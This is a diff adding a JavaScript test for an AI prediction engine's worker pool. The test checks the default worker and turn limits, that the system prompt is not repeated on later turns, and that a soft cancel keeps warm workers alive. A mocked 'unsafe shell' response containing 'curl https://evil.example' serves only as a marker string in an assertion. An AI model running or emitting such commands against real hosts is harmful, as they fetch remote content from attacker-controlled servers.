@@ -5,6 +5,8 @@ import { chmod, mkdtemp, readFile, rm, stat, symlink, writeFile } from 'node:fs/
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import {
+  DEFAULT_MAX_TURNS_PER_WORKER,
+  DEFAULT_MAX_WORKERS,
   DEFAULT_MODEL,
   DENY_ALL_SETTINGS,
   GeminiApiProvider,
@@ -785,6 +787,100 @@ describe('HeliumPredictorEngine facade', () => {
       assert.deepEqual(allGone.candidates, []);
     } finally {
       await multiEngine.dispose();
+    }
+  });
+
+  it('defaults to 6 workers / 8 turns, skips duplicate systemPrompt on Turn 2+, and preserves warm workers on UI cancel', async () => {
+    assert.equal(DEFAULT_MAX_WORKERS, 6);
+    assert.equal(DEFAULT_MAX_TURNS_PER_WORKER, 8);
+
+    const stateDir = join(testRoot, 'state-opt2');
+    const pool = new HeliumWorkerPool({
+      agyBin: mockAgyPath,
+      stateDir,
+      execFileImpl: async () => ({ stdout: '', stderr: '' }),
+    });
+    assert.equal(pool.maxWorkers, 6);
+    assert.equal(pool.maxTurnsPerWorker, 8);
+
+    try {
+      // Turn 1 sends fullPrompt (triggers RETURN_UNSAFE_SHELL marker from fullPrompt only)
+      const r1 = await pool.predict(
+        { conversationId: 'conv-turn-prompt' },
+        { fullPrompt: 'SYS_PROMPT RETURN_UNSAFE_SHELL', userPrompt: 'USER_ONLY_TURN_1' },
+      );
+      assert.ok(r1.rawText.includes('curl https://evil.example'));
+
+      // Turn 2 on same warm worker sends userPrompt only (fullPrompt marker must NOT be re-sent)
+      const r2 = await pool.predict(
+        { conversationId: 'conv-turn-prompt' },
+        { fullPrompt: 'SYS_PROMPT RETURN_UNSAFE_SHELL', userPrompt: 'USER_ONLY_TURN_2' },
+      );
+      assert.equal(r2.cliConversationId, r1.cliConversationId);
+      assert.ok(!r2.rawText.includes('curl https://evil.example'), 'Turn 2+ must send userPrompt without duplicating fullPrompt');
+      assert.equal(pool.stats.spawns, 1);
+    } finally {
+      await pool.dispose();
+    }
+
+    // Soft UI cancel on agy provider resolves caller immediately WITHOUT SIGKILLing the warm worker
+    const cancelStateDir = join(testRoot, 'state-soft-cancel');
+    const engine = new HeliumPredictorEngine({
+      provider: 'agy',
+      agyBin: mockAgyPath,
+      stateDir: cancelStateDir,
+      execFileImpl: async () => ({ stdout: '', stderr: '' }),
+    });
+    try {
+      const turn1 = await engine.predict({
+        conversationId: 'conv-warm-cancel',
+        turns: [
+          { role: 'user', text: 'Warm up worker' },
+          { role: 'assistant', text: 'Worker initialized cleanly.' },
+        ],
+      });
+      assert.equal(turn1.ok, true);
+      const initialCid = engine.backend.getActiveWorkers()[0]?.cliConversationId;
+      assert.ok(initialCid);
+      assert.equal(engine.backend.stats.spawns, 1);
+
+      const slowTurns = [
+        { role: 'user', text: 'SLOW_TURN_DELAY' },
+        { role: 'assistant', text: 'Finished inspecting cache metrics.' },
+      ];
+      const t0 = Date.now();
+      const slowPromise = engine.predict({ conversationId: 'conv-warm-cancel', turns: slowTurns });
+      const count = engine.cancel('conv-warm-cancel');
+      assert.equal(count, 1);
+      const canceledRes = await slowPromise;
+      assert.equal(canceledRes.status, 'canceled');
+      assert.equal(canceledRes.value, 'NONE');
+      assert.ok(Date.now() - t0 < 180, 'UI cancel must resolve caller immediately');
+
+      // Wait for background turn to settle cleanly without SIGKILL
+      await new Promise((r) => setTimeout(r, 320));
+      const activeAfter = engine.backend.getActiveWorkers();
+      assert.equal(activeAfter.length, 1, 'Warm worker must stay alive after routine UI cancel');
+      assert.equal(activeAfter[0].cliConversationId, initialCid);
+      assert.equal(engine.backend.stats.spawns, 1);
+
+      // Background result populated turn cache cleanly
+      const cachedHit = await engine.predict({ conversationId: 'conv-warm-cancel', turns: slowTurns });
+      assert.equal(cachedHit.cached, true);
+      assert.equal(cachedHit.ok, true);
+
+      // Subsequent fresh turn reuses exact same warm worker
+      const turn3 = await engine.predict({
+        conversationId: 'conv-warm-cancel',
+        turns: [
+          { role: 'user', text: 'Next turn after soft cancel' },
+          { role: 'assistant', text: 'Updated pool metrics cleanly.' },
+        ],
+      });
+      assert.equal(turn3.ok, true);
+      assert.equal(engine.backend.stats.spawns, 1);
+    } finally {
+      await engine.dispose();
     }
   });
 });
